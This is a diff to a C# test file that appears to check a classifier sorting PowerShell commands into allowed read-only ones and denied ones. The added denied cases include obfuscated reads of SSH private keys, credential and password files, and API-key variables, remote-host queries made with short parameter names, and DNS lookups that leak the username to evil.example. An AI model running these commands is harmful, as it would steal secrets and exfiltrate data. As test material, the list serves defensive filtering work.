@@ -70,6 +70,8 @@ public class ShellReaderTests
         "Get-Culture; Get-WinUserLanguageList", "Get-Process > $null; Get-Date",
         "Get-CimInstance -Namespace root\\wmi -ClassName WmiMonitorID | ForEach-Object { -join [char[]]($_.UserFriendlyName | Where-Object { $_ }) }", "Test-Connection 1.1.1.1 -Count 3 -ErrorAction SilentlyContinue | Select-Object Address, ResponseTime",
         "git -C \"$HOME\\source\\repos\\project\" log -5 --pretty=format:'%h %ad %s' --date=short", "git -C $HOME\\projects status --short --branch", "git status", "git log --oneline -5", "git diff --stat", "ipconfig | Select-String IPv4",
+        // a pattern may hold a star, and one file that is named may be read
+        "Select-String -Path C:\\Users\\me\\Documents\\notes.txt -Pattern 'rent.*2025'", "Select-String 'rent.*2025' C:\\Users\\me\\Documents\\notes.txt", "Get-Content notes.txt | Select-String 'a?b','c*'", "Get-ChildItem C:\\Users\\me\\Documents -s -Filter passport*", "Get-NetAdapter Wi-Fi*", "tasklist /svc",
     ];
 
     [Theory]
@@ -89,6 +91,11 @@ public class ShellReaderTests
         // private things by a detour
         "Get-ChildItem C:\\Users\\me\\.ssh | Get-Content", "gci $HOME -Recurse -Filter id_* | gc", "Get-ChildItem C:\\Users\\me\\Documents -Recurse | Select-String 'iban'", "Get-Content (Get-ChildItem C:\\Users\\me\\.ssh)[0].FullName", "$p = 'C:\\Users\\me\\.ssh\\id_rsa'; Get-Content $p",
         "Get-Content C:\\Users\\me\\.s*\\id*", "Get-Content C:\\Users\\me\\SSH~1\\key", "$x='env:SECRET'; Get-Item $x", "Get-Content ('C:\\Users\\me\\.s' + 'sh\\id_rsa')", "'C:\\Users\\me\\.ssh\\id_rsa' | Get-Content", "Get-ChildItem Env: | Where-Object { $_.Name -like '*KEY*' }", "\"$env:ANTHROPIC_API_KEY\"",
+        "Get-Content $HOME\\.git-cred*", "Get-Content C:\\Users\\me\\Documents\\passw*.txt", "gc *.txt", "Get-Content C:\\Users\\me\\Documents\\pass?ord.txt", "Select-String iban C:\\Users\\me\\Documents\\*.txt", "Select-String iban *.txt", "Select-String -Path passw* -Pattern x", "Select-String x a.txt,passw*", "Select-String -ca x passw*",
+        // another computer, by the short names of the parameter
+        "Get-Process -co some.host", "Get-Process -c some.host", "Get-Service -c some.host", "Get-Service -comp:some.host", "Get-NetAdapter -s some.host", "Get-NetAdapter -ci some.host", "Get-ADUser x -Server some.host", "Get-CimInstance Win32_PingStatus -Filter \"Address='some.host'\"", "Get-CimInstance -Query \"select * from win32_pingstatus where address='some.host'\"", "gwmi Win32_PingStatus", "tasklist -s some.host", "schtasks /query -s some.host",
+        // settings that came with a download can start a program
+        "git -C C:\\Users\\me\\Downloads\\repo status", "git -C C:\\Users\\me\\Desktop\\projects\\x diff", "git -C D:\\repo status", "git -C ..\\x log", "git -C C:\\Users\\me\\projects\\..\\Downloads\\x status", "git -C C:\\Users\\me\\Documents\\stuff log",
         // a server with a name put together from pieces
         "Get-ChildItem ('\\' + '\\evil.example\\share')", "$h='\\'; Get-Item \"$h$h\\evil.example\\x\"", "Test-Path ('\\','\\evil.example\\x' -join '')", "Get-Content \"$('\\')\\evil.example\\a\"", "Test-Connection (Get-Date)", "Resolve-DnsName \"$env:USERNAME.evil.example\"", "nslookup $env:USERNAME.evil.example",
         // files of a repository can start programs with these
